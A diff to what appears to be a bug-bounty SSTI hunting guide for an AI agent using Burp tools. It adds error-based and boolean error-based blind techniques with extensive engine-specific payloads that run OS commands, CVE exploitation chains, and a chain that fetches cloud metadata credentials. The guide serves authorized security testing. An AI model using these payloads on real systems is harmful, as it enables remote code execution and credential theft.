@@ -278,6 +278,8 @@ smarty
 
    **Burp wiring:** Call `burp_generate_collaborator_payload()` → embed the Collaborator domain in your SSTI-to-RCE payload → send via `burp_send_http1_request()` → poll `burp_get_collaborator_interactions(payloadId)` at 15s, 60s, 5min for DNS/HTTP callbacks confirming server-side execution.
 
+   **Alternative: Error-Based and Boolean Error-Based Blind (no OOB needed)** — If verbose errors are displayed OR you can detect error states (500 vs 200, length diff), use the Error-Based techniques in the `## Error-Based SSTI` and `## Boolean Error-Based Blind SSTI` sections below. These extract output from otherwise-blind injections WITHOUT time-based delays or OOB callbacks. Generic detection payload: `(1/0).zxy.zxy` (error-based) or `(3*4/2)` vs `3*)2(/4` (boolean blind).
+
 8. **Chain into impact**
    - RCE → read `/etc/passwd`, cloud metadata, env vars
    - RCE → database access via runtime SQL client
@@ -553,6 +555,307 @@ Note: HTML-escaping the input first (e.g. `escapeHTML(name)`) does NOT mitigate 
 
 ---
 
+## Error-Based SSTI
+
+**Technique (Korchagin):** Trigger an error message that reflects user-supplied data (the code execution result). Works when verbose error output is displayed. Analogous to Error-Based SQL Injection — the error message becomes the exfiltration channel. Payloads added to SSTImap v1.3.0. Lineage: the SSTI class and the Time-Based Blind technique come from Kettle's original SSTI research; Error-Based and Boolean Error-Based Blind are the first documented new exploitation techniques since.
+
+**When to use:** Verbose errors are visible in responses (stack traces, exception messages, template errors). If errors are hidden, use Boolean Error-Based Blind instead.
+
+**Companion technique — polyglot engine fingerprinting:** Hildebrand's polyglot payloads test multiple template engines in one request to identify the engine with the minimal number of requests. Only works in simple injection contexts — use for the initial fingerprint, then escalate to the per-engine probes below.
+
+### Generic Detection Payload
+```
+(1/0).zxy.zxy
+```
+Triggers an error in any language (division by zero + property access of undefined). Detect the programming language from the error message text. Earlier variant `(1/0)+zxy()` (undefined-function call) fired too early — some PHP template engines threw syntax errors during *parsing*, before any evaluation, masking the language fingerprint; the property-of-undefined form forces evaluation of the first operand (PHP evaluates all concat parts at runtime starting with the div-by-zero), producing one clean error class per language. Prefix any successful output to prevent false positives (make the result invalid so it always triggers the expected error): prefix with `Y:/A:/` or similar.
+
+### Python
+```
+# Detect language (error reflects input):
+(1/0).zxy.zxy
+
+# Reflect arbitrary output via getattr (no length limit):
+getattr("", OUTPUT)
+
+# Jinja2 variant (blocks direct getattr):
+{{ cycler.__init__.__globals__.__builtins__.getattr("", OUTPUT) }}
+
+# Jinja2 TemplateNotFound variant:
+{% include OUTPUT %}
+
+# File-not-found error reflects output:
+include(strval(OUTPUT))
+```
+**Examples:**
+- `{{ include(strval(7*7)) }}` → `No such file: 49`
+- `{{ include(shell_exec("whoami")) }}` → `No such file: root` (full command output in error)
+
+### PHP
+```
+# Detect language:
+(1/0).zxy.zxy
+
+# Reflect output via nonexistent function call:
+OUTPUT()
+
+# Reflect via fopen (nonexistent file):
+fopen(OUTPUT, "r")
+
+# Reflect via include (template inheritance engines):
+include(OUTPUT)
+
+# Reflect via call_user_func (fatal error, renders directly on page):
+call_user_func(OUTPUT)
+
+# Capture full shell output (system() only returns first line):
+shell_exec(OUTPUT)
+
+# Old Twig:
+{{_self.env.registerUndefinedFilterCallback("shell_exec")}}{%set OUTPUT=_self.env.getFilter("ls -la")%}
+
+# New Twig (dictionary to control index):
+{% set OUTPUT = {"ls -la": "shell_exec"}|map("call_user_func")|join %}
+# Trigger error:
+{{[0]|map(OUTPUT)}}  or  {%include(OUTPUT)%}
+```
+
+### Java (Expression Languages)
+```
+# Detect language (SpEL — string to number conversion):
+"".getClass().forName('java.lang.Integer').valueOf(OUTPUT)
+
+# SpEL syntax confirmation:
+T(java.lang.Integer).valueOf(OUTPUT)
+
+# SpEL — full RCE result as string:
+T(java.lang.String).getConstructor(T(byte[])).newInstance(T(java.lang.Runtime).getRuntime().exec("…").inputStream.readAllBytes())
+
+# OGNL — detect via arithmetic error (OUTPUT/0):
+OUTPUT/0
+
+# OGNL — RCE result as string:
+new String(@java.lang.Runtime@getRuntime().exec("…").inputStream.readAllBytes())
+
+# Freemarker — nonexistent class reflects output:
+${ OUTPUT?new() }
+
+# Velocity — nonexistent include reflects output:
+#include(OUTPUT)
+```
+
+### Ruby
+```
+# Detect language:
+(1/0).zxy.zxy
+
+# Reflect output via nonexistent file:
+File.read(OUTPUT)
+```
+
+### NodeJS
+```
+# Detect language:
+(1/0).zxy.zxy
+
+# Reflect via nonexistent module (if require accessible):
+require(OUTPUT)
+
+# Reflect via property of undefined:
+""["x"][OUTPUT]
+```
+
+### Elixir
+```
+# Detect language:
+(1/0).zxy.zxy
+
+# Reflect via list index with string instead of atom:
+[1, 2][OUTPUT]
+
+# Reflect OS command output:
+[1, 2][elem(System.shell(" … "), 0)]
+```
+
+### Payload Development Rules
+- Add a prefix that makes any output invalid (prevents false positives when output happens to be valid): `Y:/A:/`, `A:/`, or a random string — targets rarely have files/classes/attributes starting with these.
+- Ensure long and multiline outputs are not truncated (Python `include()` truncates at 199 chars — use `getattr()` instead).
+- Syntax errors do NOT provide data exfiltration (they interrupt parsing before evaluation) — only runtime errors reflect data.
+- Common error triggers: nonexistent files, nonexistent modules, property access on undefined/null, nonexistent functions/classes/attributes, arithmetic on wrong types.
+
+---
+
+## Boolean Error-Based Blind SSTI
+
+**Technique (Korchagin):** Conditionally trigger an error in only one branch of a comparison, while the other branch succeeds. The error state (500 vs 200, length change, header change) becomes the oracle — like Error-Based Blind SQL Injection. **Eliminates time-based delays** — much faster than Time-Based Blind. Payloads added to SSTImap v1.3.0.
+
+**When to use:** Verbose errors are NOT displayed (production apps), but you can detect the error state (status code, response length, headers change). Works even when only a 500 error page is shown.
+
+### Error Detection Methodology
+1. Establish baseline with numeric payloads (avoid syntax errors): send `7*7` style expressions multiple times.
+2. Compare these response parameters for stability (within 5% for numeric values):
+   - HTTP response code, response time, response encoding, response length (bytes + characters), word count, line count, header count, cookie count, redirect count, final URL, Content-Type, Server header.
+3. Send **two pairs** of similar payloads (minimal differences within each pair) to mitigate false positives from WAF/proxy/random issues.
+4. First request is discarded (application may behave differently on first connection from new IP).
+5. Condition: **error triggers when injection result is FALSE/invalid** (not true) — this prevents errors from our payload being confused with errors we deliberately trigger.
+
+### Generic Detection Payloads (syntax-based)
+```
+Pair 1: (3*4/2)   vs   3*)2(/4
+Pair 2: ((7*8)/(2*4))   vs   7)(*)8)(2/(*4
+```
+First payload in each pair = valid syntax (normal response). Second = syntax error (error response). If responses differ → Code Injection/SSTI detected WITHOUT needing to identify the language first.
+
+### Python
+```
+# Oracle: division by boolean (True=1 no error, False=0 → div-by-zero):
+1 / ( OUTPUT )
+
+# Detection pairs:
+'a'.join('bc') == 'bac'  and  'a'.join('bc') == 'abc'   # True and False
+bool('False') == True     and  bool('True') == False      # True and False
+
+# Code eval:
+1 / ( bool(eval( … )) )
+
+# OS command (Python 3.6+):
+1 / ( os.popen( … )._proc.wait() == 0 )
+
+# Jinja2 variant (blocks direct builtins):
+{{ 1 / (not not cycler.__init__.__globals__.__builtins__.eval( … )) }}
+```
+
+### PHP
+```
+# Oracle: division by boolean:
+1 / ( … )
+
+# Detection pairs:
+'2' + '3' == 5  and  '2' + '5' == 3    # True and False
+strlen('2') == 1  and  strlen('1') == 2  # True and False
+
+# Code eval:
+true && eval( … )
+
+# OS command return code:
+pclose(popen( … , "wb")) == 0
+
+# Old Twig (marker string appended on success):
+{{_self.env.registerUndefinedFilterCallback("shell_exec")}}
+{{1/ (_self.env.getFilter("… && echo SSTIMAP")|trim('\n') ends with "SSTIMAP")}}
+
+# New Twig:
+{{1/({"… &&echo SSTIMAP":"shell_exec"}|map("call_user_func")|join|trim('\n') ends with "SSTIMAP")}}
+```
+
+### Java (SpEL / OGNL / Freemarker / Velocity)
+```
+# SpEL oracle (ternary + string concat to avoid type errors):
+1/(( … )?1:0)+""
+
+# SpEL detection pair 1 (integer additions confirming Java evaluation):
+"".getClass().forName('java.lang.Integer').valueOf('1') + 1
+
+# SpEL detection pair 2 (large integer additions — overflow in exactly one case):
+# e.g. two additions where one exceeds Integer.MAX_VALUE and errors/wraps
+
+# SpEL OS command:
+"".getClass().forName('java.lang.Runtime').getRuntime().exec(" … ").waitFor()==0
+
+# SpEL syntax confirmation (SpEL-specific):
+T(java.lang.Integer).valueOf('1')
+
+# OGNL oracle (same idea):
+1/(( … )?1:0)+""
+
+# OGNL detection:
+@java.lang.Integer@valueOf('1')
+
+# OGNL OS command:
+@java.lang.Runtime@getRuntime().exec(" … ").waitFor()==0
+
+# OGNL implicit type-conversion quirk — parentheses change coercion order:
+#   1 * (123 + 456) + "abc" + 1 * (123 + 456)  → "579abc579"     (arithmetic evaluated first)
+#   (123 + 456) + "abc" + (123 + 456)          → "579abc123456"  (once a string is in scope, later ints coerce to strings)
+#   → parenthesize every arithmetic subexpression in OGNL payloads, or the type-conversion oracle lies.
+
+# Freemarker (Nicolas Verdier payload):
+${1/(( … )?string('1','0')?eval)}
+
+# Freemarker detection pairs:
+1.0 == 1.0  and  1.0 == 0.1
+2 > 1       and  1 > 2
+
+# Freemarker OS command (marker string):
+"freemarker.template.utility.Execute"?new()(" … && echo SSTIMAP")?chop_linebreak?ends_with("SSTIMAP")
+
+# Velocity detection pair 1 (conditional include of nonexistent file):
+#if(false)#include("Y:/A:/true")#end   vs   #if(true)#include("Y:/A:/false")#end
+
+# Velocity detection pair 2 (object equality check):
+#set($o=1.0)#if($o.equals(0.1))#include("Y:/A:/xxx")#end   vs   #set($o=1.0)#if($o.equals(1.0))#include("Y:/A:/xxx")#end
+
+# Velocity OS command:
+…#set($res=$proc.exitValue())#if($res != 0)#include("Y:/A:/xxx")#end
+```
+
+### Ruby
+```
+# Oracle (double negation + logical or):
+1/(!!( … )&&1||0)
+
+# Detection pairs:
+(2 + 3).to_s == '5'  and  (2 + 5).to_s == '3'
+'2'.length == 1       and  '1'.length == 2
+
+# Code eval:
+!!eval( … )
+
+# OS command:
+system( … )
+```
+
+### NodeJS
+```
+# Oracle (division by zero returns NaN in JS, so use attribute access of undefined):
+[""][0 + !( … )]["length"]
+
+# Detection pairs:
+typeof(1) + 2 == "number2"  and  typeof(2) + 1 == "number2"
+parseInt("5x") == 5          and  parseInt("x5") == 5
+
+# Code eval:
+eval( … )
+
+# OS command (Node 5.7+):
+require('child_process').spawnSync( … , options={shell:true}).status===0
+```
+
+### Elixir
+```
+# Oracle:
+1/(( … )&&1||0)
+
+# Detection pairs:
+String.length("2") == 1  and  String.length("1") == 2
+is_boolean(false) == true  and  is_boolean(true) == false
+
+# Code eval:
+elem(Code.eval_string( … ), 0)
+
+# OS command return code:
+elem(System.shell( … ), 1) == 0
+```
+
+### Payload Development Rules
+- Use **two pairs** of payloads per test (minimal intra-pair differences) to eliminate false positives.
+- Error should trigger when injection result is **false/invalid** — not true — to distinguish deliberate errors from accidental ones.
+- For detection: use unique function names, syntax features, or implicit type conversions as distinguishing markers.
+- Type conversion: add 0 for numbers, concatenate empty string for strings, use `&& true` for booleans, double negation for boolean-to-int via ternary.
+- OS command success: compare exit code to 0, or check output ends with a marker string you appended.
+- **Open directions (unwritten payloads):** SQLi-style bit-by-bit character-oracle payloads for both techniques — current checks yield one bit per request (exit code / marker string). Also: OAST and time-based oracles driven by template-engine features (loops, includes) rather than OS binaries, removing dependence on the target OS and available binaries.
+
+---
+
 ## Common Root Causes
 
 1. **User input concatenated into template strings** — The most common pattern. Developer builds a template string with `.format()` or string interpolation: `EmailTemplate(f"Dear {{name}}, your invoice {{invoice_id}}").render(user_input=...). If any user-supplied field is also wrapped in `{{...}}, the engine evaluates it.
@@ -643,6 +946,8 @@ Minimum bar: server-side code execution (data exfil, file read, process manipula
 
 If you can't demonstrate at least one of: command output in response, file read, or OOB callback from `id`/`whoami`/`nslookup`, do not file the report as RCE. File as "Potential SSTI" with Medium severity.
 
+**Error-Based and Boolean Error-Based Blind alternatives to OOB:** If verbose errors are shown, extract output via Error-Based payloads (output embedded in error message = confirmed execution, not just detection). If only error state is detectable, use Boolean Error-Based Blind to extract data bit-by-bit or command results via conditional errors — a confirmed conditional error pattern (true→200, false→500) demonstrating command output or file read counts as RCE proof equivalent to OOB callback. Time-based delays are NOT required for these techniques.
+
 ---
 
 ## Real Impact Examples
@@ -682,6 +987,14 @@ Distilled from 6 publicly-disclosed HackerOne SSTI reports (5 exploitable findin
 
 - **#3584149** — Invalid: the researcher sent `curl -os{system("sleep 10")} --url oast.fun` and mistook curl's own CLI `{...}` globbing error ("unmatched close brace/bracket") for server-side template evaluation; the 200/10s was curl fetching a Collaborator URL, not SSTI. Teaches: a **shell/CLI parsing artifact is not a template signal** — require server-side reflection in the response or email before logging anything.
 
+### Error-Based / Boolean Error-Based Blind (Korchagin)
+
+- **CVE-2025-13204** — expr-eval (Node.js). Discord bot constructor: mathematical expression tag evaluated via vulnerable expr-eval module. Result converted to number (NaN on success, full error text on failure), blocking direct reflection. Error-Based technique extracted output: the payload reached `Object.constructor` from inside the math-tag syntax without breaking the tag, built a function returning `process.mainModule.require('child_process').execSync('id')`, and relied on the `require()` error message carrying the command output. → Error-Based SSTI section.
+- **CVE-2025-1302** — JSONPath Plus < 10.3.0. Injection via function constructor in extended condition syntax. Error-Based + Boolean Error-Based Blind enabled output extraction in ALL injection contexts (previous payloads only worked in specific contexts). → Error-Based + Boolean Blind sections.
+- **CVE-2022-23614** — Twig sandbox bypass via `|sort` filter passing PHP function name. Boolean Error-Based Blind extended blind sandbox bypass: `{{ 1 / (["cmd >>/dev/null && echo -n 1", "0"]|sort("system")|first == "0") }}` enables bit-by-bit extraction. Also: `ob_start()` + `call_user_func()` for Error-Based output exfiltration in Twig:
+`{% set a = ["error_reporting", "1"]|sort("ini_set") %}` → `{% set b = ["ob_start", "call_user_func"]|sort("call_user_func") %}` → `{{ ["ls", 0]|sort("system") }}` → `{% set a = ["ob_end_flush", []]|sort("call_user_func_array") %}`. → Twig section + Boolean Blind.
+- **Dust.JS** — Code injection inside `if` condition passed to `eval()`. Error-Based technique examined global variables to find `context.global` for result access: `{@if cond="context.global.sstimap='test' "}{/if}{sstimap}`. → Error-Based SSTI section.
+
 ---
 
 ## Validation Subagent
@@ -702,6 +1015,7 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 - **`hunt-ssrf`** — Template engines often expose URL fetchers/filters before they expose the runtime, giving you SSRF before RCE. Chain primitive: Twig `{{ include('http://169.254.169.254/latest/meta-data/iam/security-credentials/') }}` or Jinja2 with `url_for`/custom filters → AWS metadata exfil → cloud creds.
 - **`hunt-file-upload`** — Office docs, SVGs, and email templates uploaded by the user are common SSTI surfaces (the server re-renders them). Chain primitive: upload a DOCX whose `word/document.xml` contains `${T(java.lang.Runtime).getRuntime().exec("id")}` to a Velocity/Freemarker-driven mail-merge → RCE.
 - **`security-arsenal`** — Reach for the engine-specific escape payload tree: Jinja2 class-walker variants (`__subclasses__()[N]` index hunting), Twig `_self.env` registerUndefinedFilterCallback, Freemarker `?new()` Execute, ERB backticks, Velocity `$class.inspect`, Smarty `{php}...{/php}`, plus the WAF-bypass variants (`{{request|attr('application')|...}}`, Unicode escapes, `{%print(...)%}`).
+- **`security-arsenal` / SSTImap** — Use [SSTImap](https://github.com/vladko312/SSTImap) v1.3.0+ for automated detection. It supports Error-Based and Boolean Error-Based Blind techniques with payloads for Python, PHP, Java, Ruby, NodeJS, and Elixir, plus generic detection. Extra modules at [SSTImap extras](https://github.com/vladko312/extras).
 - **`triage-validation`** — Apply the Pre-Severity Gate before claiming Critical RCE. A `{{7*7}} → 49` reflection inside a sandboxed engine (e.g., Twig sandbox mode, Jinja2 SandboxedEnvironment with no escape) is Medium SSTI, not Critical RCE. Prove `id`/OOB DNS callback with a unique marker before writing the report.
 
 **Chain primitives (operational order):**
